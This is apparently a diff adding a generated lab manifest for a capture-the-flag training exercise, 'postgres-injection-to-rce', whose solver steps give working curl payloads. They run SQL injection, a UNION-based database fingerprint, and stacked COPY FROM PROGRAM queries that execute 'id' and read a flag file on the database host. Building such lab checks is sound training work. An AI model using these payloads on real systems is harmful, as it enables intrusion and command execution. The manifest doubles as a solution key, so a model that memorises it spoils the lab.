@@ -1,0 +1,48 @@
+# Generated from platform/labs/Web/web-3-4-postgres-injection-to-rce/lab.yaml by scripts/generate-lab-manifests.py.
+# Do not edit by hand; change the lab definition or the generator.
+lab_id: web-3-4-postgres-injection-to-rce
+track: Web
+difficulty: advanced
+source: platform/labs/Web/web-3-4-postgres-injection-to-rce/lab.yaml
+expected_services:
+- port: 80
+  protocol: tcp
+- port: 8080
+  protocol: tcp
+health_timeout_seconds: 60
+solver:
+  image: ocr-tester:latest
+  command: /tests/web-3-4-postgres-injection-to-rce.sh
+  steps:
+  - name: Tracking portal health endpoint responds
+    command: curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}:8080/health
+    expect: '200'
+  - name: A normal tracking request returns the example ticket
+    command: curl -s --get --data-urlencode 'ref=TX88000013' http://{target.webapp}:8080/track | grep -o 'TX88000013' | head -n 1
+    expect: TX88000013
+  - name: Boolean injection returns the full ticket table
+    command: curl -s --get --data-urlencode "ref=TX88000013' OR 1=1--" http://{target.webapp}:8080/track | grep -o '120 tickets'
+    expect: 120 tickets
+  - name: UNION SELECT reveals database identity
+    command: curl -s --get --data-urlencode "ref=' UNION SELECT version(),current_user,current_database(),NULL--" http://{target.webapp}:8080/track | grep -o 'PostgreSQL 16'
+    expect: PostgreSQL 16
+  - name: COPY FROM PROGRAM runs a command on the database host
+    command: curl -s --get --data-urlencode "ref=TX'; COPY artex_out FROM PROGRAM 'id'; --" http://{target.webapp}:8080/track | grep -o 'COPY 1'
+    expect: COPY 1
+  - name: Command output is read back through the scratch table
+    command: curl -s --get --data-urlencode "ref=' UNION SELECT out,NULL,NULL,NULL FROM artex_out--" http://{target.webapp}:8080/track | grep -o 'uid=114(postgres)'
+    expect: uid=114(postgres)
+  - name: The access log records the COPY FROM PROGRAM attempt
+    command: curl -s http://{target.webapp}:8080/logs | grep -c 'COPY artex_out FROM PROGRAM'
+    expect: '1'
+  - name: The database-host flag is recovered through COPY FROM PROGRAM
+    command: curl -s --get --data-urlencode "ref=TX'; COPY artex_out FROM PROGRAM 'cat /var/lib/postgresql/flag.txt'; --" http://{target.webapp}:8080/track >/dev/null && curl -s --get --data-urlencode "ref=' UNION SELECT out,NULL,NULL,NULL FROM artex_out--" http://{target.webapp}:8080/track | grep -o 'OCR{[^}]*}'
+    expect: '{flag}'
+expected_flag_count: 1
+expected_flag: '{flag}'
+forbidden_networks:
+- control-plane
+- database
+- other-learners
+max_memory_mb: 384
+max_cpu: 0.4
